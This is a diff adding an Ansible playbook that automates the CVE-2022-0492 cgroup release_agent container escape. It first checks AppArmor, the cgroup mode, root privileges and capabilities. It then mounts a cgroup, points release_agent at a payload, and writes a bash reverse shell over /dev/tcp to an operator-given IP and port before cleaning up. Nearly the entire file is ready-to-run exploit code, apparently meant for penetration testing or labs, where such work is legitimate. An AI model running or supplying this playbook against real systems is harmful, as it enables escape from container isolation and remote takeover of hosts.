@@ -1,0 +1,142 @@
+- name: Run CVE-2022-0492 "Carpediem" exploit
+  hosts: container
+  gather_facts: true
+  vars:
+    reverse_shell_ip: ""
+    reverse_shell_port: ""
+
+  pre_tasks:
+    - name: Check reverse shell port
+      assert:
+        that:
+          - reverse_shell_port|int > 0
+          - reverse_shell_port|int < 65536
+        fail_msg: "Please provide a valid port"
+        quiet: true
+
+    - name: Check that reverse shell IP is valid
+      assert:
+        that:
+          - reverse_shell_ip|ansible.utils.ipaddr
+        fail_msg: "Please provide a valid IP address"
+        quiet: true
+
+  post_tasks:
+
+    - name: "Disabling notify_on_release"
+      shell: "echo 0 > /tmp/cgrp/x/notify_on_release"
+
+    - name: Remove child cgroup
+      command: rmdir /tmp/cgrp/x
+
+    - name: Reset release agent
+      shell: "echo \"\" > /tmp/cgrp/release_agent"
+
+    - name: Unmount cgroup
+      command: umount /tmp/cgrp
+  
+    - name: Remove mount point
+      file:
+        path: /tmp/cgrp
+        state: absent
+
+  tasks:
+    - block:
+      - name: Detect container
+        debug:
+          msg: "{{ item }}: {{ ansible_facts[item|string] }}"
+        with_items:
+          - virtualization_role
+          - virtualization_type
+
+      - name: Register AppArmor security profile
+        shell: "cat /proc/$$/attr/current"
+        register: apparmor_profile
+
+      - name: Register cgroup mode
+        shell: "[ $(stat -fc %T /sys/fs/cgroup/) = \"cgroup2fs\" ] && echo \"unified\" || ( [ -e /sys/fs/cgroup/unified/ ] && echo \"hybrid\" || echo \"legacy\")"
+        register: cgroups_mode
+
+      - name: Register current user
+        command: whoami
+        register: current_user
+
+      - name: Register capabilities
+        shell: cat /proc/self/status | tr '\t' ' ' | grep Cap | cut -d ":" -f2 | uniq | grep -v '0000000000000000' | head -n1
+        register: capabilities
+
+      - name: Parse capabilities
+        delegate_to: localhost
+        command: capsh --decode="{{ capabilities.stdout }}"
+        register: caps
+        become: true
+
+      - name: Print collected info
+        debug:
+           msg: "Apparmor profile: {{ apparmor_profile.stdout }}, cgroups_mode: {{ cgroups_mode.stdout }}, current_user: {{ current_user.stdout }}, capabilities: {{ caps.stdout }}"
+
+      - name: Check that all conditions for attack are met
+        fail:
+          msg: "Apparmor should be disabled"
+        when: "'disabled' not in apparmor_profile.stdout and 'unconfined' not in apparmor_profile.stdout or apparmor_profile.stdout|length == 0"
+
+      - name: Check that all conditions for attack are met
+        fail:
+          msg: "cgroups mode should be legacy or hybrid"
+        when: "'unified' in cgroups_mode.stdout"
+
+      - name: Check that all conditions for attack are met
+        fail:
+           msg: "Current use should be root"
+        when: "current_user.stdout != 'root'"
+
+      - name: Check that all conditions for attack are met
+        fail:
+           msg: "CAP_SYS_ADMIN and CAP_DAC_OVERRIDE should be enabled"
+        when: "'cap_sys_admin' not in caps.stdout and 'cap_dac_override' not in caps.stdout"
+
+      - name: Print success message
+        debug:
+          msg: "Reconnaissance phase completed. Performing attack."
+
+    - name: "Create parent dir"
+      file:
+        path: /tmp/cgrp
+        state: directory
+
+    - name: "Mount cgroup"
+      command: mount -t cgroup -o rdma cgroup /tmp/cgrp
+
+    - name: "Create child group"
+      file:
+        path: /tmp/cgrp/x
+        state: directory
+
+    - name: "Enabling notify_on_release"
+      shell: "echo 1 > /tmp/cgrp/x/notify_on_release"
+
+    - name: "Searching for container root overlay"
+      vars:
+        regex: 's/.*\perdir=\([^,]*\).*/\1/p'
+      shell: "sed -n {{ regex | regex_escape() }} /etc/mtab"
+      register: overlay
+
+    - name: "Setting release_agent"
+      shell: "echo \"{{ overlay.stdout + '/cmd' }}\" > /tmp/cgrp/release_agent"
+ 
+    - name: "Writing payload"
+      vars:
+        shebang: "#!/bin/bash"
+      copy:
+         dest: "/cmd"
+         mode: 755
+         content: |
+           {{ shebang }}
+           bash -i >& /dev/tcp/{{ reverse_shell_ip }}/{{ reverse_shell_port }} 0>&1
+
+    - name: Trigger release agent
+      shell: "echo $$ > /tmp/cgrp/x/cgroup.procs"
+
+    - name: Print success
+      debug:
+        msg: "Check your listener. If all successed, you should have escaped the container!"
